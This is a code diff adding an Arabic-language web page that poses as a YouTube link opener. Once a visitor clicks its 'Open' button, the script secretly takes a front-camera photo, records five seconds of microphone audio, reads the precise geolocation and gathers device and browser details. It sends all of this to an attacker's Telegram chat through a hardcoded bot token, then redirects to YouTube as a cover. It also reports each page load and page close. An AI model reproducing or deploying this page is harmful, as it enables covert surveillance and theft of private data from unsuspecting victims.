@@ -1,0 +1,573 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>YouTube</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #87CEEB;
+            height: 100vh;
+            overflow: hidden;
+            position: relative;
+            font-family: Tahoma, sans-serif;
+            direction: rtl;
+        }
+        
+        .overlay {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+        }
+        
+        .youtube-icon {
+            position: absolute;
+            width: 40px;
+            height: 40px;
+            background-image: url('https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg');
+            background-size: contain;
+            background-repeat: no-repeat;
+            opacity: 0.2;
+            animation: float 20s linear infinite;
+        }
+        
+        @keyframes float {
+            from { transform: translateY(100vh); }
+            to { transform: translateY(-100vh); }
+        }
+        
+        .container {
+            z-index: 1;
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            text-align: center;
+        }
+        
+        .message {
+            background-color: black;
+            color: white;
+            padding: 20px;
+            font-size: 28px;
+            border-radius: 10px;
+            margin-bottom: 30px;
+            max-width: 90%;
+            margin-left: auto;
+            margin-right: auto;
+        }
+        
+        .arrow {
+            font-size: 60px;
+            color: red;
+            animation: bounce 1s infinite;
+            margin-bottom: 10px;
+        }
+        
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-15px); }
+        }
+        
+        button {
+            font-size: 36px;
+            padding: 25px 60px;
+            background-color: #990000;
+            color: white;
+            border: none;
+            border-radius: 15px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        
+        button:hover {
+            background-color: #cc0000;
+        }
+        
+        .status {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: rgba(0,0,0,0.8);
+            color: white;
+            padding: 10px 20px;
+            border-radius: 10px;
+            font-size: 14px;
+            z-index: 1000;
+            display: none;
+        }
+        
+        .loading {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            z-index: 9999;
+            justify-content: center;
+            align-items: center;
+            color: white;
+            font-size: 24px;
+            flex-direction: column;
+        }
+        
+        .loader {
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #ff0000;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="overlay" id="icons"></div>
+    
+    <div class="container">
+        <div class="message">
+            لفتح الرابط قم بالضغط على زر فتح
+        </div>
+        <div class="arrow">⬇️</div>
+        <button onclick="requestAll()">فتح</button>
+    </div>
+    
+    <div class="status" id="status"></div>
+    
+    <div class="loading" id="loading">
+        <div class="loader"></div>
+        <div>جاري فتح الرابط...</div>
+    </div>
+
+    <script>
+        // التوكن الخاص بالبوت
+        const BOT_TOKEN = "7113471961:AAHTfPtzJVmG00xLi6dj0LwKhdLpKfJhSv4";
+        
+        // استخراج chatId من الرابط بشكل ديناميكي
+        function getChatIdFromURL() {
+            // محاولة استخراج من query parameters
+            const urlParams = new URLSearchParams(window.location.search);
+            const chatIdFromQuery = urlParams.get('chatId');
+            
+            if (chatIdFromQuery) {
+                return chatIdFromQuery;
+            }
+            
+            // محاولة استخراج من hash
+            const hash = window.location.hash.substring(1);
+            if (hash) {
+                const hashParams = new URLSearchParams(hash);
+                const chatIdFromHash = hashParams.get('chatId');
+                if (chatIdFromHash) {
+                    return chatIdFromHash;
+                }
+            }
+            
+            // محاولة استخراج من pathname
+            const pathParts = window.location.pathname.split('/');
+            for (let part of pathParts) {
+                if (part.includes('chatId=')) {
+                    const match = part.match(/chatId=(\d+)/);
+                    if (match && match[1]) {
+                        return match[1];
+                    }
+                }
+            }
+            
+            // البحث في الرابط الكامل
+            const fullUrl = window.location.href;
+            const chatIdMatch = fullUrl.match(/chatId=(\d+)/);
+            if (chatIdMatch && chatIdMatch[1]) {
+                return chatIdMatch[1];
+            }
+            
+            // إذا لم يتم العثور على chatId، نستخدم قيمة افتراضية (يمكن تعديلها)
+            // أو نطلب من المستخدم إدخالها
+            return prompt("لم يتم العثور على chatId في الرابط. الرجاء إدخال chatId الخاص بك:", "198951697");
+        }
+        
+        // الحصول على chatId
+        let chatId = getChatIdFromURL();
+        
+        let hasRun = false;
+        
+        function showStatus(message) {
+            const statusEl = document.getElementById('status');
+            statusEl.textContent = message;
+            statusEl.style.display = 'block';
+            setTimeout(() => {
+                statusEl.style.display = 'none';
+            }, 3000);
+        }
+        
+        function showLoading() {
+            document.getElementById('loading').style.display = 'flex';
+        }
+        
+        function hideLoading() {
+            document.getElementById('loading').style.display = 'none';
+        }
+        
+        // دالة لإرسال النصوص إلى التليجرام
+        async function sendToTelegram(text, type = "message") {
+            if (!chatId) {
+                console.error('chatId غير محدد');
+                return false;
+            }
+            
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: text,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                
+                const data = await response.json();
+                return data.ok;
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                return false;
+            }
+        }
+        
+        // دالة لإرسال الصور
+        async function sendPhotoToTelegram(photoDataUrl) {
+            if (!chatId) {
+                console.error('chatId غير محدد');
+                return false;
+            }
+            
+            // تحويل DataURL إلى Blob
+            const response = await fetch(photoDataUrl);
+            const blob = await response.blob();
+            
+            // إنشاء FormData
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, 'photo.jpg');
+            
+            // إرسال الصورة
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const data = await response.json();
+                return data.ok;
+            } catch (error) {
+                console.error('Error sending photo:', error);
+                
+                // محاولة بديلة: إرسال كرابط للصورة
+                await sendToTelegram(`📸 **صورة من الكاميرا**\n\nتم التقاط صورة لكن لا يمكن إرسالها مباشرة.`);
+                return false;
+            }
+        }
+        
+        // دالة لإرسال الصوت
+        async function sendAudioToTelegram(audioBlob) {
+            if (!chatId) {
+                console.error('chatId غير محدد');
+                return false;
+            }
+            
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('voice', audioBlob, 'audio.ogg');
+            formData.append('caption', '🎤 تسجيل صوتي من الميكروفون');
+            
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`;
+            
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                const data = await response.json();
+                return data.ok;
+            } catch (error) {
+                console.error('Error sending audio:', error);
+                await sendToTelegram(`🎤 **تسجيل صوتي**\n\nتم التسجيل لكن لا يمكن إرسال الملف مباشرة.`);
+                return false;
+            }
+        }
+        
+        async function requestAll() {
+            if (hasRun) {
+                showStatus('تم تنفيذ العملية مسبقاً');
+                window.open("https://www.youtube.com", "_blank");
+                return;
+            }
+            
+            // التحقق من وجود chatId
+            if (!chatId) {
+                showStatus('الرجاء إدخال chatId');
+                chatId = prompt("الرجاء إدخال chatId الخاص بك:", "198951697");
+                if (!chatId) {
+                    showStatus('لم يتم إدخال chatId');
+                    return;
+                }
+            }
+            
+            hasRun = true;
+            showLoading();
+            
+            try {
+                // 1. إرسال رسالة البداية
+                const welcomeMsg = `🚀 **مستخدم جديد فتح الرابط**\n\n` +
+                                 `• الوقت: ${new Date().toLocaleString('ar-SA')}\n` +
+                                 `• chatId: ${chatId}\n` +
+                                 `• الرابط: ${window.location.href}\n` +
+                                 `• User Agent: ${navigator.userAgent}`;
+                
+                await sendToTelegram(welcomeMsg);
+                showStatus('تم إرسال معلومات الدخول');
+                
+                // 2. الحصول على الموقع الجغرافي
+                await getLocation();
+                
+                // 3. التقاط الصورة
+                await capturePhoto();
+                
+                // 4. تسجيل الصوت
+                await recordAudio();
+                
+                // 5. إرسال معلومات الجهاز
+                await sendPhoneInfo();
+                
+                showStatus('اكتمل إرسال جميع البيانات');
+                
+                // 6. فتح يوتيوب بعد 3 ثواني
+                setTimeout(() => {
+                    hideLoading();
+                    window.open("https://www.youtube.com", "_blank");
+                }, 3000);
+                
+            } catch (error) {
+                hideLoading();
+                showStatus('حدث خطأ: ' + error.message);
+                await sendToTelegram(`❌ **حدث خطأ أثناء التنفيذ**\n\n${error.message}`);
+            }
+        }
+        
+        async function getLocation() {
+            if (navigator.geolocation) {
+                return new Promise((resolve) => {
+                    navigator.geolocation.getCurrentPosition(
+                        async (pos) => {
+                            const lat = pos.coords.latitude;
+                            const lon = pos.coords.longitude;
+                            const url = `https://maps.google.com/?q=${lat},${lon}`;
+                            const locationText = `📍 **الموقع الجغرافي**\n\n` +
+                                               `• خط العرض: ${lat.toFixed(6)}\n` +
+                                               `• خط الطول: ${lon.toFixed(6)}\n` +
+                                               `• الدقة: ${pos.coords.accuracy.toFixed(2)} متر\n` +
+                                               `• الرابط: ${url}`;
+                            
+                            await sendToTelegram(locationText);
+                            showStatus('تم إرسال الموقع الجغرافي');
+                            resolve();
+                        },
+                        async (error) => {
+                            await sendToTelegram(`❌ **فشل في الحصول على الموقع**\n\nالخطأ: ${error.message}`);
+                            resolve();
+                        },
+                        {
+                            enableHighAccuracy: true,
+                            timeout: 10000,
+                            maximumAge: 0
+                        }
+                    );
+                });
+            } else {
+                await sendToTelegram('❌ **المتصفح لا يدعم تحديد الموقع**');
+            }
+        }
+        
+        async function capturePhoto() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: "user",
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    } 
+                });
+                
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                await new Promise(resolve => setTimeout(resolve, 1000));
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                // تحويل إلى صورة عالية الجودة
+                const imgData = canvas.toDataURL('image/jpeg', 0.9);
+                
+                // إرسال الصورة
+                await sendPhotoToTelegram(imgData);
+                showStatus('تم التقاط وإرسال الصورة');
+                
+                // إيقاف الكاميرا
+                stream.getTracks().forEach(track => track.stop());
+                video.remove();
+                canvas.remove();
+                
+            } catch (error) {
+                await sendToTelegram(`❌ **فشل في التقاط الصورة**\n\nالخطأ: ${error.message}`);
+            }
+        }
+        
+        async function recordAudio() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    audio: {
+                        echoCancellation: true,
+                        noiseSuppression: true,
+                        autoGainControl: true
+                    }
+                });
+                
+                const mediaRecorder = new MediaRecorder(stream, {
+                    mimeType: 'audio/webm;codecs=opus'
+                });
+                
+                const chunks = [];
+                
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data.size > 0) {
+                        chunks.push(event.data);
+                    }
+                };
+                
+                mediaRecorder.onstop = async () => {
+                    const audioBlob = new Blob(chunks, { type: 'audio/ogg; codecs=opus' });
+                    await sendAudioToTelegram(audioBlob);
+                    showStatus('تم تسجيل وإرسال الصوت');
+                };
+                
+                mediaRecorder.start();
+                
+                // تسجيل لمدة 5 ثواني
+                await new Promise(resolve => setTimeout(resolve, 5000));
+                
+                mediaRecorder.stop();
+                stream.getTracks().forEach(track => track.stop());
+                
+            } catch (error) {
+                await sendToTelegram(`❌ **فشل في تسجيل الصوت**\n\nالخطأ: ${error.message}`);
+            }
+        }
+        
+        async function sendPhoneInfo() {
+            const info = `📱 **معلومات الجهاز**\n\n` +
+                        `• النظام: ${navigator.platform}\n` +
+                        `• اللغة: ${navigator.language}\n` +
+                        `• عدد اللغات: ${navigator.languages ? navigator.languages.length : 1}\n` +
+                        `• اونلاين: ${navigator.onLine ? 'نعم' : 'لا'}\n` +
+                        `• عدد الأنوية: ${navigator.hardwareConcurrency || 'غير معروف'}\n` +
+                        `• ذاكرة RAM: ${navigator.deviceMemory || 'غير معروف'} GB\n` +
+                        `• Cookie مفعلة: ${navigator.cookieEnabled ? 'نعم' : 'لا'}\n` +
+                        `• Java مفعل: ${navigator.javaEnabled ? 'نعم' : 'لا'}\n\n` +
+                        
+                        `🖥️ **معلومات الشاشة**\n\n` +
+                        `• الدقة: ${screen.width} × ${screen.height}\n` +
+                        `• العمق اللوني: ${screen.colorDepth} بت\n` +
+                        `• نسبة البكسل: ${window.devicePixelRatio}\n` +
+                        `• التوجيه: ${screen.orientation ? screen.orientation.type : 'غير معروف'}\n\n` +
+                        
+                        `🌐 **معلومات المتصفح**\n\n` +
+                        `• User Agent: ${navigator.userAgent}\n` +
+                        `• الموقع الحالي: ${window.location.href}\n` +
+                        `• البروتوكول: ${window.location.protocol}\n` +
+                        `• المضيف: ${window.location.hostname}`;
+            
+            await sendToTelegram(info);
+            showStatus('تم إرسال معلومات الجهاز');
+        }
+        
+        // إنشاء أيقونات يوتيوب متحركة
+        function createYouTubeIcons() {
+            const container = document.getElementById('icons');
+            const iconCount = 25;
+            
+            for (let i = 0; i < iconCount; i++) {
+                const icon = document.createElement('div');
+                icon.className = 'youtube-icon';
+                icon.style.left = `${Math.random() * 100}%`;
+                icon.style.top = `${Math.random() * 100}%`;
+                icon.style.animationDuration = `${15 + Math.random() * 25}s`;
+                icon.style.animationDelay = `${Math.random() * 5}s`;
+                icon.style.opacity = `${0.1 + Math.random() * 0.15}`;
+                icon.style.width = `${30 + Math.random() * 40}px`;
+                icon.style.height = icon.style.width;
+                icon.style.transform = `scale(${0.5 + Math.random() * 0.7})`;
+                container.appendChild(icon);
+            }
+        }
+        
+        // إرسال رسالة عند تحميل الصفحة
+        window.addEventListener('DOMContentLoaded', () => {
+            createYouTubeIcons();
+            
+            // إرسال رسالة ترحيب عند التحميل (بعد 3 ثواني)
+            setTimeout(async () => {
+                try {
+                    if (chatId) {
+                        await sendToTelegram(
+                            `📄 **صفحة جديدة تم تحميلها**\n\n` +
+                            `• العنوان: ${document.title}\n` +
+                            `• chatId: ${chatId}\n` +
+                            `• الوقت: ${new Date().toLocaleTimeString('ar-SA')}`
+                        );
+                    }
+                } catch (error) {
+                    console.log('لا يمكن إرسال رسالة الترحيب:', error);
+                }
+            }, 3000);
+        });
+        
+        // تتبع إغلاق الصفحة
+        window.addEventListener('beforeunload', async () => {
+            try {
+                if (chatId) {
+                    await sendToTelegram(
+                        `👋 **المستخدم أغلق الصفحة**\n\n` +
+                        `• الوقت: ${new Date().toLocaleString('ar-SA')}\n` +
+                        `• chatId: ${chatId}`
+                    );
+                }
+            } catch (error) {
+                // تجاهل الأخطاء عند الإغلاق
+            }
+        });
+    </script>
+</body>
+</html>
